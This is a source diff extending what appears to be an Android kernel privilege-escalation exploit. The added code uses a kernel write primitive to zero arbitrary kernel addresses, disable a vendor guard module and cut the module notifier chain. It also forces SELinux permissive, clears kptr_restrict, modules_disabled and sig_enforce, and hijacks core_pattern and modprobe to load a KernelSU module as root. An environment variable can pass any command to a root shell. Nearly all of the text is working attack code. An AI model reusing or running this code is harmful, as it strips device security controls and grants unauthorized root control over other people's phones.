++    FILE *f;
++    unsigned long long v = 0;
++
++    snprintf(path, sizeof path, "/sys/module/%s/sections/%s", mod, sec);
++    f = fopen(path, "r");
++    if (!f)
++        return 0;
++    if (fscanf(f, "%llx", &v) != 1)
++        v = 0;
++    fclose(f);
++    return v;
++}
++
++/* 写一个 64 位内核指针：input_value 记录是 [type:2][code:2][value:4]，
++ * 写到 addr-2 正好让 code/value 覆盖指针的低 6 字节，高 2 字节 0xffff 保留。 */
++static int wr64(struct pchain *pc, unsigned long long addr,
++                unsigned long long val, long spray_n) {
++    if (g_uchain)
++        return uchain_re(pc, addr - 2, EV_PWR, (unsigned)(val & 0xffff),
++                         (int)((val >> 16) & 0xffffffff));
++    return pchain_re(pc, addr - 2, EV_PWR, (unsigned)(val & 0xffff),
++                     (int)((val >> 16) & 0xffffffff), spray_n);
++}
++
++static int zero_stage(struct pchain *pc, long spray_n) {
++    int i, bad = 0;
++
++    if (g_zero_n <= 0)
++        return 0;
++    printf("[*] zero stage: %d target(s), uchain=%d\n", g_zero_n, g_uchain);
++    for (i = 0; i < g_zero_n; i++)
++        if (zero_one(pc, g_zero_addr[i], spray_n) != 0)
++            bad++;
++    printf("[%c] zero stage: %d/%d ok\n", bad ? '!' : '+', g_zero_n - bad,
++           g_zero_n);
++    return bad ? -1 : 0;
++}
++
+ static int run_real_cred(struct anchor *a, unsigned long long base,
+                          unsigned long long slide, const struct exp_opts *o)
+ {
+@@ -4883,6 +5599,15 @@
+                 oracle_shutdown();
+                 return 1;
+             }
++            /* Neutralise kernel-side gates while the chain is still live.
++             * Failures abort before finit_module: a half-cleared guard is
++             * worse than a clean miss. */
++            if (zero_stage(&pa, spray_n) != 0) {
++                printf("[-] zero stage failed; not loading ksu\n");
++                oracle_shutdown();
++                return 1;
++            }
++
+             /* No pad trigger remains: disarm the system-wide kmem probe
+              * before the loader runs. */
+             oracle_shutdown();
+@@ -4898,6 +5623,11 @@
+         printf("[+] exec sh in place (cred == real_cred)\n");
+         PLOG("exec in place eff=%#llx\n", eff);
+         oracle_shutdown();
++        {
++            const char *post = getenv("CVE99491_POST");
++            if (post && *post)
++                execl("/system/bin/sh", "sh", "-c", post, (char *)NULL);
++        }
+         execl("/system/bin/sh", "sh", "-c",
+               "{ id; echo ---; getenforce; echo ---; "
+               "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd):' "
+@@ -4913,6 +5643,56 @@
+  * setcon.  Maintained; the reworked bootstrap+uinput flow measured 5/5 on a
+  * clean-boot block.
+  */
++/* 只读侦察（最小读版）：逐个小读遍历 modules 链表，找 vr 的基址 */
++static void dump_modules_vr(struct pchain *pa, unsigned long long slide,
++                            long spray_n) {
++    const unsigned long long head = 0xffffffc0825e7d18ULL + slide; /* modules */
++    unsigned char prev[64], z[64], out[64];
++    unsigned long long node = 0;
++    int found = 0;
++
++    memset(z, 0, sizeof z);
++    if (read_static(pa, head, z, out, 8, spray_n) != 0) {
++        printf("[mod] 读 modules 头失败\n");
++        return;
++    }
++    memcpy(&node, out, 8);
++    printf("[mod] head=%#llx first=%#llx\n", head, node);
++    for (int i = 0; i < 80 && node && node != head && !found; i++) {
++        unsigned long long mod = node - 8, base = 0, next = 0;
++        char name[57];
++
++        memcpy(prev, z, sizeof prev);
++        if (read_static(pa, mod + 24, prev, out, 56, spray_n) != 0) {
++            printf("[mod] 读名字失败 @%#llx\n", mod);
++            break;
++        }
++        memcpy(name, out, 56); name[56] = 0;
++        memcpy(prev, z, sizeof prev);
++        if (read_static(pa, mod + 448, prev, out, 8, spray_n) != 0) {
++            printf("[mod] 读基址失败 @%#llx\n", mod);
++            break;
++        }
++        memcpy(&base, out, 8);
++        if (!strcmp(name, "vr")) {
++            printf("[mod] *** vr mod=%#llx text=%#llx\n", mod, base);
++            found = 1;
++            break;
++        }
++        if ((i % 10) == 0)
++            printf("[mod] %2d %-18s text=%#llx\n", i, name, base);
++        memcpy(prev, z, sizeof prev);
++        if (read_static(pa, node, prev, out, 8, spray_n) != 0) {
++            printf("[mod] 读 next 失败 @%#llx\n", node);
++            break;
++        }
++        memcpy(&next, out, 8);
++        node = next;
++    }
++    if (!found)
++        printf("[mod] 前 80 个模块里没找到 vr\n");
++}
++
+ static int run_tracefs(struct anchor *a, unsigned long long base,
+                        unsigned long long slide, const struct exp_opts *o)
+ {
+@@ -5030,6 +5810,12 @@
+             } else {
+                 abort_armed_and_park("uinput trigger unavailable");
+             }
++            if (getenv("CVE99491_DUMP_VR2"))
++                dump_modules_vr(&pa, slide, o->spray_n);
++            if (getenv("CVE99491_RECON_ONLY")) {
++                printf("[recon] done (read-only)\n");
++                return 0;
++            }
+         }
+ 
+         /* ids: the EV_SYN uinput event carries the kernel's 8-byte zero
+@@ -5039,6 +5825,15 @@
+                                  .started = 1 };
+             uint32_t ids[4] = { ~0u, ~0u, ~0u, ~0u };
+ 
++            if (getenv("CVE99491_KEEP_EUID")) {
++                /* vivo vr.ko 会击杀 euid==0 的进程；只把 fsuid/fsgid 归零，
++                 * 保留 euid=2000，capable() 仍全部通过。 */
++                printf("[*] keep euid=2000, 只置 fsuid/fsgid=0\n");
++                if (uchain_re(&cp, R + CR_EUID + 8, EV_SYN, SYN_REPORT, 0) < 0 ||
++                    uchain_re(&cp, R + CR_EUID + 12, EV_SYN, SYN_REPORT, 0) < 0)
++                    abort_armed_and_park("fsuid write failed");
++                goto ids_done;
++            }
+             if (uchain_re(&cp, R + CR_UID, EV_SYN, SYN_REPORT, 0) < 0)
+                 abort_armed_and_park("uid write failed");
+             if (write(go, "p", 1) != 1 ||
+@@ -5047,6 +5842,7 @@
+             printf("[*] uid probe: uid=%u euid=%u gid=%u egid=%u\n",
+                    ids[0], ids[1], ids[2], ids[3]);
+         }
++ids_done:
+         {
+             struct {
+                 unsigned off, idx;
+@@ -5165,17 +5961,237 @@
+         if (o->ksu) {
+             int tries = 0;
+ 
+-            if (selinux_off_uchain(a, base, slide, &tries) < 0)
+-                restore_enforcing_and_park("selinux permissive write missed");
++            if (selinux_off_uchain(a, base, slide, &tries) < 0) {
++                printf("[!] selinux permissive missed (tries=%d); continue\n",
++                       tries);
++                PLOG("permissive missed tries=%d; continue\n", tries);
++            } else
+             printf("[+] selinux permissive (selinux_state=%#llx, tries=%d)\n",
+                    slide + SYM_SELINUX_STATE, tries);
+         }
+ 
++        /* Neutralise kernel-side gates before the KSU child is forked. */
++        if (o->ksu && g_zero_n > 0) {
++            struct pchain zc = { .a = a, .base = base, .slide = slide,
++                                 .started = 1 };
++            if (zero_stage(&zc, o->spray_n) != 0) {
++                printf("[-] zero stage failed; not loading ksu\n");
++                return 1;
++            }
++        }
++
+         if (o->ksu) {
+             char rep[160] = "";
+             int status = 0;
+             int ready = 0;
+ 
++        /* 侦察用：扫 kprobe_table，找挂在 load_module 上的厂商 kprobe
++         * （familiar 的 stage kprobe 同款思路）。只读，不改。 */
++        {
++            const char *post = getenv("CVE99491_POST");
++
++            if (g_uchain) {
++                struct pchain cp = { .a = a, .base = base, .slide = slide,
++                                     .started = 1 };
++                unsigned long long tab = SYM_KPROBE_TABLE + slide;
++                unsigned long long lm = SYM_LOAD_MODULE + slide;
++                unsigned char buf[128], prev[128];
++                int b, hit = 0, seen = 0, hx = 0;
++
++                for (b = 0; b < KP_TABLE_BUCKETS; b++) {
++                    unsigned long long node = 0;
++                    int depth = 0;
++
++                    memset(prev, 0x41, sizeof(prev));
++                    if (uchain_read(&cp, tab + 8 * b, prev, buf, 8) != 0)
++                        continue;
++                    memcpy(&node, buf, 8);
++                    while (node && depth < 8) {
++                        unsigned long long addr = 0, pre = 0, post = 0;
++                        unsigned long long nx = 0, name = 0;
++
++                        memset(prev, 0x41, sizeof(prev));
++                        if (uchain_read(&cp, node, prev, buf, 0x50) != 0)
++                            break;
++                        memcpy(&nx, buf, 8);
++                        memcpy(&addr, buf + KP_ADDR, 8);
++                        memcpy(&name, buf + KP_NAME, 8);
++                        memcpy(&pre, buf + KP_PRE, 8);
++                        memcpy(&post, buf + KP_POST, 8);
++                        seen++;
++                        printf("[kpx] %#llx addr=%#llx pre=%#llx post=%#llx\n",
++                               node, addr, pre, post);
++                        if (pre && (pre < SYM_KERNEL_BASE + slide ||
++                                    pre >= SYM_KERNEL_BASE + slide + 0x3000000) &&
++                            hx < 24) {
++                            unsigned char pb[64];
++                            int k;
++
++                            memset(prev, 0x41, sizeof(prev));
++                            if (uchain_read(&cp, pre, prev, pb, 64) == 0) {
++                                printf("[kph] pre=%#llx ", pre);
++                                for (k = 0; k < 64; k++)
++                                    printf("%02x", pb[k]);
++                                printf("\n");
++                                hx++;
++                            }
++                        }
++                        PLOG("kpx %#llx addr=%#llx pre=%#llx post=%#llx\n",
++                             node, addr, pre, post);
++                        if (addr == lm) {
++                            hit++;
++                            printf("[kp] %#llx addr=%#llx pre=%#llx post=%#llx name=%#llx\n",
++                                   node, addr, pre, post, name);
++                            PLOG("kp %#llx pre=%#llx post=%#llx name=%#llx\n",
++                                 node, pre, post, name);
++                            {
++                                unsigned long long lhead = node + KP_LIST;
++                                unsigned long long ln = 0;
++                                unsigned char lb[0x50], l8[8];
++                                int li = 0;
++
++                                memset(prev, 0x41, sizeof(prev));
++                                if (uchain_read(&cp, lhead, prev, l8, 8) == 0)
++                                    memcpy(&ln, l8, 8);
++                                while (ln && ln != lhead && li < 8) {
++                                    unsigned long long sub = ln - KP_LIST;
++                                    unsigned long long snext = 0, spre = 0;
++                                    unsigned long long saddr = 0;
++
++                                    memset(prev, 0x41, sizeof(prev));
++                                    if (uchain_read(&cp, sub, prev, lb,
++                                                    0x50) != 0)
++                                        break;
++                                    memcpy(&snext, lb + KP_LIST, 8);
++                                    memcpy(&saddr, lb + KP_ADDR, 8);
++                                    memcpy(&spre, lb + KP_PRE, 8);
++                                    printf("[kpl] sub=%#llx addr=%#llx pre=%#llx\n",
++                                           sub, saddr, spre);
++                                    PLOG("kpl sub=%#llx addr=%#llx pre=%#llx\n",
++                                         sub, saddr, spre);
++                                    /* 聚合链里挂着 load_module 的 kretprobe（pre =
++                                     * pre_handler_kretprobe）。它的结构体就在守卫模块
++                                     * 的 .bss 里：bss = node - 0x348。据此推出基址，
++                                     * 再清 deny kprobe / kretprobe / return handler。 */
++                                    if (spre == SYM_PRE_KRETPROBE + slide) {
++                                        unsigned long long bb = sub - 0x348;
++                                        unsigned long long rel[3] = {
++                                            0x308, 0x388, 0x3c8
++                                        };
++                                        int gz;
++
++                                        g_guard_bss = bb;
++                                        printf("[+] guard .bss = %#llx (node %#llx)\n",
++                                               bb, sub);
++                                        PLOG("guard bss %#llx node %#llx\n", bb, sub);
++                                        if (!getenv("CVE99491_KSU_PROBE")) {
++                                            for (gz = 0; gz < 3; gz++) {
++                                                unsigned char chk[8];
++                                                unsigned long long v = ~0ULL;
++                                                unsigned long long t = bb + rel[gz];
++
++                                                if (uchain_re(&cp, t, EV_SYN,
++                                                              SYN_REPORT, 0) != 0) {
++                                                    printf("[-] guard write failed %#llx\n", t);
++                                                    PLOG("guard write failed %#llx\n", t);
++                                                    continue;
++                                                }
++                                                memset(prev, 0x41, sizeof(prev));
++                                                if (uchain_read(&cp, t, prev, chk, 8) == 0)
++                                                    memcpy(&v, chk, 8);
++                                                printf("[+] guard %#llx -> %#llx\n", t, v);
++                                                PLOG("guard %#llx now %#llx\n", t, v);
++                                            }
++                                        }
++                                        if (!getenv("CVE99491_KSU_PROBE"))
++                                            kallsyms_probe();
++                                    }
++                                    ln = snext;
++                                    li++;
++                                }
++                            }
++                        }
++                        node = nx;
++                        depth++;
++                    }
++                }
++                printf("[%c] kprobe scan seen=%d load_module_hits=%d lm=%#llx\n",
++                       hit ? '+' : '-', seen, hit, lm);
++                PLOG("kprobe scan seen=%d hits=%d lm=%#llx\n", seen, hit, lm);
++            }
++        }
++            /* 探针模式：只扫描并清 pre_handler，不装载模块。
++             * 用来把「清守卫失败」和「模块本身炸内核」两件事分开。 */
++            if (getenv("CVE99491_KSU_PROBE")) {
++                pid_t h;
++
++                (void)!write(go, "Q", 1);
++                usleep(10000);
++                printf("[+] probe-only: 已跳过模块装载\n");
++                PLOG("probe-only skip loader\n");
++                h = fork();
++                if (h == 0)
++                    park_holder();
++                printf("[+] armed holder pid %d (probe-only)\n", (int)h);
++                return 0;
++            }
++            /* === stage notifier（剪链）===
++             * trace_module_nb 是模块通知链上第一个内核节点，+0x8 是它的
++             * next。把它清成 0 = 在第一个内核节点处剪断整条链，后面所有
++             * notifier（含厂商守卫挂在 MODULE_STATE_COMING 上的那个）全部
++             * 失效。8 字节全零写即可，不依赖模块 BSS 布局，也不用遍历链。
++             * 静态地址 0xffffffc0825f4cc8（trace_module_nb + 8）。 */
++            if (!getenv("CVE99491_KSU_PROBE")) {
++                struct pchain nc = { .a = a, .base = base, .slide = slide,
++                                     .started = 1 };
++                unsigned long long tgt = 0xffffffc0825f4cc8ULL + slide;
++                unsigned char pb[16], rb[16];
++                unsigned long long now = ~0ULL;
++
++                printf("[not] cut trace_module_nb.next @ %#llx\n", tgt);
++                PLOG("not cut trace_module_nb.next %#llx\n", tgt);
++                if (uchain_re(&nc, tgt, EV_SYN, SYN_REPORT, 0) != 0) {
++                    printf("[-] 剪链写失败\n");
++                    PLOG("notifier cut write failed\n");
++                } else {
++                    memset(pb, 0x5a, sizeof(pb));
++                    if (read_static(&nc, tgt, pb, rb, 8, o->spray_n) == 0)
++                        memcpy(&now, rb, 8);
++                    printf("[%c] next now=%#llx (want 0)\n",
++                           now == 0 ? '+' : '-', now);
++                    PLOG("notifier next now=%#llx\n", now);
++                }
++            }
++
++            /* 装载前必须再开一次 permissive：finit_module 会走
++             * kernel_read_file，u:r:shell:s0 在 Enforcing 下直接被 SELinux 拒
++             * （EPERM）。前面的 setcon/恢复步骤会把 enforcing 拉回来，所以
++             * 这里必须重新开窗并校验，开着 enforce=1 去装载注定白跑。 */
++            {
++                int zt = 0, zk;
++
++                for (zk = 0; zk < 3; zk++) {
++                    if (selinux_enforce_now() == 0) {
++                        zt = 1;
++                        break;
++                    }
++                    (void)selinux_off_uchain(a, base, slide, &zt);
++                    usleep(20000);
++                }
++                printf("[%c] pre-load enforcing=%d\n", 
++                       selinux_enforce_now() == 0 ? '+' : '-',
++                       selinux_enforce_now());
++                PLOG("pre-load enforcing=%d\n", selinux_enforce_now());
++                if (selinux_enforce_now() != 0) {
++                    printf("[-] 装载前仍为 Enforcing，放弃（SELinux 会拒 kernel_read_file）\n");
++                    PLOG("pre-load still enforcing; abort\n");
++                    oracle_shutdown();
++                    return 1;
++                }
++            }
++
++            /* 到这一步 SELinux 已经是 permissive，写 /data/adb 才不会被拒
++             * （之前放在剪链前，enforce=1 时 fopen 直接失败）。 */
+             /* Inline loader: the wait child materialises cap_effective from
+              * the patched permitted set and calls ksu_boot_inline itself. */
+             printf("[+] waking the inline ksu loader (slide=%#llx)\n", slide);
+@@ -5187,8 +6203,28 @@
+                 !strncmp(rep, "K 0 ", 4) &&
+                 WIFEXITED(status) && WEXITSTATUS(status) == 0)
+                 ready = 1;
++            if (!ready &&
++                (module_present("dshtestx") || module_present("kernelsu") ||
++                 module_present("ksu"))) {
++                printf("[+] 模块已在 /proc/modules 里（loader 报错但实际装载成功）\n");
++                PLOG("module present despite loader rc\n");
++                ready = 1;
++            }
+             if (ready) {
++                int zt = 0;
++                char rep2[32];
++
+                 printf("[+] ksu ready\n");
++                /* 模块 init 恢复了 enforcing；父进程持有写链，重开 permissive，
++                 * 再让子进程（uid=0）去跑 post-fs-data / services / zygote。 */
++                (void)selinux_off_uchain(a, base, slide, &zt);
++                usleep(30000);
++                printf("[stage] parent enforce=%d\n", selinux_enforce_now());
++                PLOG("parent enforce=%d\n", selinux_enforce_now());
++                (void)rep2;
++                printf("[stage] 等待孙进程收尾（post-fs-data/services/zygote）\n");
++                sleep(6);
++                printf("[stage] 收尾窗口结束\n");
+             } else {
+                 printf("[-] ksu failed\n");
+                 /* The wait child's inline loader restores Enforcing on its
+@@ -5204,6 +6240,40 @@
+             return ready ? 0 : 1;
+         }
+ 
++        /* 侦察用：用 8 字节全零词把 kptr_restrict 清零，kallsyms 才给
++         * 真地址。代价是把紧随其后的 ptr_key 低 32 位清零（只影响 %p 哈希）。 */
++        {
++            const char *post = getenv("CVE99491_POST");
++
++            if (!o->ksu && post && *post) {
++                struct pchain cp = { .a = a, .base = base, .slide = slide,
++                                     .started = 1 };
++                unsigned long long kp = SYM_KPTR_RESTRICT + slide;
++                int ok = 0;
++
++                for (int i = 0; i < 4 && !ok; i++)
++                    if (uchain_re(&cp, kp, EV_SYN, SYN_REPORT, 0) == 0)
++                        ok = 1;
++                printf("[%c] kptr_restrict zeroed (%#llx)\n", ok ? '+' : '-',
++                       kp);
++            }
++        }
++        /* 侦察用：在把子进程交给 sh 之前临时关掉 SELinux 强制，
++         * 否则 uid 0 的 shell 域也读不了 kallsyms / sysfs。脚本收尾会
++         * 自己 setenforce 1；这里失败也不影响提权本身。 */
++        {
++            const char *post = getenv("CVE99491_POST");
++
++            if (!o->ksu && post && *post) {
++                int tries = 0;
++
++                if (selinux_off_uchain(a, base, slide, &tries) == 0)
++                    printf("[+] selinux permissive for recon (tries=%d)\n",
++                           tries);
++                else
++                    printf("[!] permissive write missed; recon limited\n");
++            }
++        }
+         printf("[+] elevating child to /system/bin/sh\n");
+         (void)!write(go, "X", 1);
+         {
+@@ -5560,7 +6630,10 @@
+             (void)setgid(0);
+             (void)setuid(0);
+             char shcmd[512];
++            const char *post = getenv("CVE99491_POST");
+ 
++            if (post && *post)
++                execl("/system/bin/sh", "sh", "-c", post, (char *)NULL);
+             snprintf(shcmd, sizeof(shcmd),
+                      "{ id; echo ---; getenforce; echo ---; "
+                      "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd):' "
+@@ -5576,6 +6649,7 @@
+     park_holder();
+ }
+ 
++
+ static void usage(FILE *out, const char *p) {
+     fprintf(out,
+         "usage: %s --mode=MODE [--ksu] [--cache] [--spray N]\n"
+@@ -5594,6 +6668,8 @@
+         "  --spread N MS  spray count and spread window\n"
+         "  --cpu N        pinned CPU (0..7)\n"
+         "  --force-fire   bypass the one-fire-per-boot RUN guard\n"
++        "  --zero=A,B,C   zero these kernel addresses (8 bytes each) and\n"
++        "                 read each one back before continuing\n"
+         "                 (a PARKED boot always refuses)\n"
+         "  --syms PATH    ko-syms table (default "
+         CVE99491_WORKDIR "/ko-syms-<uname release>.txt)\n"
+@@ -5618,7 +6694,12 @@
+ }
+ 
+ int main(int argc, char **argv) {
++    signal(SIGPIPE, SIG_IGN);
+     const char *mode_name = "real_cred";
++    setvbuf(stdout, NULL, _IONBF, 0);   /* panic 前也能看到最后一步 */
++    setvbuf(stderr, NULL, _IONBF, 0);
++    if (getenv("CVE99491_NO_ORACLE"))
++        g_oracle_disable = 1;
+     const char *cli_pm_backend = NULL;
+     const char *syms_path = NULL;
+     const char *profile_path = NULL;
+@@ -5703,6 +6784,9 @@
+                 syms_path = argv[++i];
+             } else if (!strcmp(argv[i], "--force-fire")) {
+                 g_force_fire = 1;
++            } else if (!strncmp(argv[i], "--zero=", 7)) {
++                if (parse_zero_list(argv[i] + 7) != 0)
++                    return 2;
+             } else if (!strcmp(argv[i], "pm-probe")) {
+                 pm_probe = 1;
+                 if (i + 1 < argc && argv[i + 1][0] != '-')
+diff -ruN release-src/upstream/src/ksu_boot.c release-src/exp-src/ksu_boot.c
+--- release-src/upstream/src/ksu_boot.c	2026-11-25 21:36:22.162999285 +0800
++++ release-src/exp-src/ksu_boot.c	2026-11-26 21:34:39.110999888 +0800
+@@ -24,6 +24,10 @@
+ #include <stdlib.h>
+ #include <string.h>
+ #include <sys/stat.h>
++#include <sys/resource.h>
++#include <sys/prctl.h>
++#include <sys/socket.h>
++#include <signal.h>
+ #include <sys/syscall.h>
+ #include <sys/utsname.h>
+ #include <sys/wait.h>
+@@ -1139,6 +1143,17 @@
+         return -EACCES;
+     }
+     unlink(c->ko);
++    {
++        const char *local = getenv("CVE99491_KSU_MODULE");
++        if (local && local[0] && file_size(local) > 0) {
++            if (copy_file(local, c->ko, 0644) != 0) {
++                printf("[-] ksu: cannot copy local module %s\n", local);
++                return -EACCES;
++            }
++            printf("[ksu] module from %s (%ld bytes)\n", local, file_size(c->ko));
++            return 0;
++        }
++    }
+     ksu_module_ko(c->prof, ko_name, sizeof(ko_name));
+     snprintf(mod, sizeof(mod), "%s_%s", c->kmi, ko_name);
+     av[0] = c->ksud;
+@@ -1255,6 +1270,216 @@
+         printf("[-] ksu: ko_patch failed\n");
+         return -EIO;
+     }
++    /* 厂商可能打开 modules_disabled / sig_enforce，先尝试解除 */
++    {
++        const char *mp = "/proc/sys/kernel/modules_disabled";
++        char cur[8] = {0};
++        int rd = open(mp, O_RDONLY | O_CLOEXEC);
++        int w;
++        if (rd >= 0) { (void)!read(rd, cur, sizeof(cur) - 1); close(rd); }
++        w = open(mp, O_WRONLY | O_CLOEXEC);
++        if (w >= 0) {
++            if (write(w, "0\n", 2) > 0)
++                printf("[ksu] modules_disabled %s -> 0\n", cur[0] ? cur : "?");
++            else
++                printf("[ksu] modules_disabled write errno=%d (was %s)\n",
++                       errno, cur[0] ? cur : "?");
++            close(w);
++        } else {
++            printf("[ksu] modules_disabled open errno=%d\n", errno);
++        }
++    }
++    {
++        static const char *dbg[] = {
++            "/sys/kernel/security/lockdown",
++            "/proc/sys/kernel/modules_disabled",
++            "/sys/module/module/parameters/sig_enforce",
++            "/sys/module/kernel/parameters/panic_on_warn",
++        };
++        for (unsigned i = 0; i < sizeof(dbg) / sizeof(dbg[0]); i++) {
++            char b[128];
++            int r = open(dbg[i], O_RDONLY | O_CLOEXEC);
++            if (r < 0) { printf("[ksu] %s open errno=%d\n", dbg[i], errno); continue; }
++            ssize_t n = read(r, b, sizeof(b) - 1);
++            close(r);
++            if (n < 0) { printf("[ksu] %s read errno=%d\n", dbg[i], errno); continue; }
++            b[n] = 0;
++            for (ssize_t k = 0; k < n; k++) if (b[k] == '\n') b[k] = ' ';
++            printf("[ksu] %s = %s\n", dbg[i], b);
++        }
++    }
++    {
++        const char *se = "/sys/module/module/parameters/sig_enforce";
++        int w = open(se, O_WRONLY | O_CLOEXEC);
++        if (w >= 0) {
++            if (write(w, "0\n", 2) > 0) printf("[ksu] sig_enforce -> 0\n");
++            else printf("[ksu] sig_enforce write errno=%d\n", errno);
++            close(w);
++        } else {
++            printf("[ksu] sig_enforce open errno=%d (%s)\n", errno, se);
++        }
++    }
++    /* 测试保护名单：把模块名从 kernelsu 改成 dshtestx，看 EPERM 是否消失 */
++    if (getenv("CVE99491_KO_RENAME")) {
++        int rf = open(patched, O_RDWR | O_CLOEXEC);
++        if (rf >= 0) {
++            struct stat st2;
++            if (fstat(rf, &st2) == 0 && st2.st_size > 0 && st2.st_size < (1 << 20)) {
++                char *blob = malloc((size_t) st2.st_size);
++                if (blob && read(rf, blob, (size_t) st2.st_size) == st2.st_size) {
++                    int nrep = 0;
++                    for (size_t o = 0; o + 8 <= (size_t) st2.st_size; o++) {
++                        if (!memcmp(blob + o, "kernelsu", 8)) {
++                            memcpy(blob + o, "dshtestx", 8);
++                            nrep++;
++                        }
++                    }
++                    if (nrep) {
++                        if (lseek(rf, 0, SEEK_SET) == 0 &&
++                            write(rf, blob, (size_t) st2.st_size) == st2.st_size)
++                            printf("[ksu] module 名已改成 dshtestx（%d 处）\n", nrep);
++                    }
++                }
++                free(blob);
++            }
++            close(rf);
++        }
++    }
++    {
++        FILE *sf2 = fopen("/proc/self/status", "r");
++        char line[256];
++        if (sf2) {
++            while (fgets(line, sizeof line, sf2)) {
++                if (!strncmp(line, "CapEff", 6) || !strncmp(line, "Seccomp", 7) ||
++                    !strncmp(line, "NoNewPrivs", 10) || !strncmp(line, "Uid", 3))
++                    printf("[self] %s", line);
++            }
++            fclose(sf2);
++        }
++    }
++    {
++        /* 探针：capable(CAP_SYS_MODULE)/modules_disabled 若失败，这里也会 EPERM；
++         * 若通过，NULL 参数应返回 EFAULT。 */
++        long pr;
++        int pe;
++        errno = 0;
++        pr = syscall(SYS_init_module, NULL, 0UL, NULL);
++        pe = errno;
++        printf("[ksu] probe init_module(NULL)=%ld errno=%d\n", pr, pe);
++    }
++    /* vivo 研究结论：用户态 insmod 会被 vr.ko 标记，而内核 umh 拉起的进程
++     * 不会。这里用 core_pattern 触发 umh，让内核以原生 root 上下文跑加载脚本。 */
++    if (getenv("CVE99491_UMH")) {
++        const char *sh = "%s/umh.sh";
++        char sp[256], logp[256], cp[300];
++        FILE *f;
++        snprintf(sp, sizeof sp, sh, work);
++        snprintf(logp, sizeof logp, "%s/umh.log", work);
++        remove(logp);
++        f = fopen(sp, "w");
++        if (f) {
++            fprintf(f, "#!/system/bin/sh\n");
++            fprintf(f, "{ id; cat /proc/self/attr/current; "
++                       "/vendor/bin/insmod %s; echo rc=$?; } > %s 2>&1\n",
++                    patched, logp);
++            fclose(f);
++            chmod(sp, 0755);
++        }
++        /* 更可靠的 umh 入口：modprobe_path + request_module */
++        {
++            int mf = open("/proc/sys/kernel/modprobe", O_WRONLY | O_CLOEXEC);
++            if (mf >= 0) {
++                if (write(mf, sp, strlen(sp)) > 0) {
++                    printf("[ksu] modprobe -> %s\n", sp);
++                    {
++                        int sk = socket(AF_INET, SOCK_DGRAM, 132);
++                        if (sk >= 0) close(sk);
++                    }
++                } else {
++                    printf("[ksu] modprobe write errno=%d\n", errno);
++                }
++                close(mf);
++            } else {
++                printf("[ksu] modprobe open errno=%d\n", errno);
++            }
++        }
++        snprintf(cp, sizeof cp, "|/system/bin/sh %s", sp);
++        {
++            int cfd = open("/proc/sys/kernel/core_pattern", O_WRONLY | O_CLOEXEC);
++            if (cfd >= 0) {
++                if (write(cfd, cp, strlen(cp)) > 0)
++                    printf("[ksu] core_pattern -> umh\n");
++                else
++                    printf("[ksu] core_pattern write errno=%d\n", errno);
++                close(cfd);
++            } else {
++                printf("[ksu] core_pattern open errno=%d\n", errno);
++            }
++        }
++        {
++            struct rlimit rl = { RLIM_INFINITY, RLIM_INFINITY };
++            pid_t c;
++            /* 改过 cred 后 dumpable 会被清零，core_pattern helper 就不会被拉起 */
++            (void)prctl(PR_SET_DUMPABLE, 1, 0, 0, 0);
++            setrlimit(RLIMIT_CORE, &rl);
++            c = fork();
++            if (c == 0) {
++                (void)prctl(PR_SET_DUMPABLE, 1, 0, 0, 0);
++                setrlimit(RLIMIT_CORE, &rl);
++                raise(SIGSEGV);
++                _exit(1);
++            } else if (c > 0) {
++                int st2 = 0;
++                waitpid(c, &st2, 0);
++            }
++            sleep(4);
++            {
++                char rb[160] = {0};
++                int rf2 = open("/proc/sys/kernel/core_pattern", O_RDONLY | O_CLOEXEC);
++                if (rf2 >= 0) {
++                    (void)!read(rf2, rb, sizeof(rb) - 1);
++                    close(rf2);
++                    printf("[ksu] core_pattern now=%s", rb);
++                }
++            }
++            f = fopen(logp, "r");
++            if (f) {
++                char lb[256];
++                printf("[ksu] umh.log:\n");
++                while (fgets(lb, sizeof lb, f))
++                    printf("[umh] %s", lb);
++                fclose(f);
++            } else {
++                printf("[ksu] umh 未触发（无日志）\n");
++            }
++        }
++    }
++    /* 工具作者用的手法：把执行域切到 vendor_modprobe，再用 /vendor/bin/insmod。
++     * 注意：这条路不传 allow_shell=1，走它装载的话 shell 永远用不了 su。
++     * 所以只在显式设为非 0 时才启用（run.sh 会传字符串 "0"，getenv 非 NULL，
++     * 直接用 getenv 判断会让它恒真）。 */
++    {
++        const char *vi = getenv("CVE99491_VENDOR_INSMOD");
++
++    if (vi && *vi && atoi(vi) != 0) {
++        pid_t vp = fork();
++        if (vp == 0) {
++            int ef = open("/proc/self/attr/exec", O_WRONLY | O_CLOEXEC);
++            if (ef >= 0) {
++                (void)!write(ef, "u:r:vendor_modprobe:s0", 22);
++                close(ef);
++            }
++            execl("/vendor/bin/insmod", "insmod", patched, (char *) NULL);
++            _exit(127);
++        } else if (vp > 0) {
++            int vst = 0;
++            waitpid(vp, &vst, 0);
++            printf("[ksu] vendor_insmod exit=%d%s\n",
++                   WIFEXITED(vst) ? WEXITSTATUS(vst) : -1,
++                   WIFEXITED(vst) && WEXITSTATUS(vst) == 0 ? " (ok)" : "");
++        }
++    }
++    }
+     fd = open(patched, O_RDONLY | O_CLOEXEC);
+     if (fd < 0)
+         return -errno;
+@@ -1263,6 +1488,46 @@
+     err = errno;
+     close(fd);
+     printf("[ksu] finit_module=%ld errno=%d\n", rc, err);
++    if (rc != 0 && err == EPERM) {
++        /* 有些厂商只钩 finit_module，换 init_module 再试 */
++        int f2 = open(patched, O_RDONLY | O_CLOEXEC);
++        struct stat st3;
++        if (f2 >= 0 && fstat(f2, &st3) == 0 && st3.st_size > 0 &&
++            st3.st_size < (32 << 20)) {
++            void *img = malloc((size_t) st3.st_size);
++            if (img && read(f2, img, (size_t) st3.st_size) == st3.st_size) {
++                long rc2;
++                int err2;
++                errno = 0;
++                rc2 = syscall(SYS_init_module, img, (unsigned long) st3.st_size,
++                              KSU_ALLOW_SHELL_ARGS);
++                err2 = errno;
++                printf("[ksu] init_module=%ld errno=%d\n", rc2, err2);
++                if (rc2 == 0) { rc = 0; err = 0; }
++            }
++            free(img);
++        }
++        if (f2 >= 0) close(f2);
++    }
++    if (rc != 0) {
++        FILE *pp = popen("dmesg 2>/dev/null | grep -iE 'avc|module|lockdown|signature|denied|selinux' | tail -30", "r");
++        if (pp) {
++            char lb[256];
++            int shown = 0;
++            while (fgets(lb, sizeof lb, pp)) {
++                if (strstr(lb, "module") || strstr(lb, "Module") ||
++                    strstr(lb, "lockdown") || strstr(lb, "Lockdown") ||
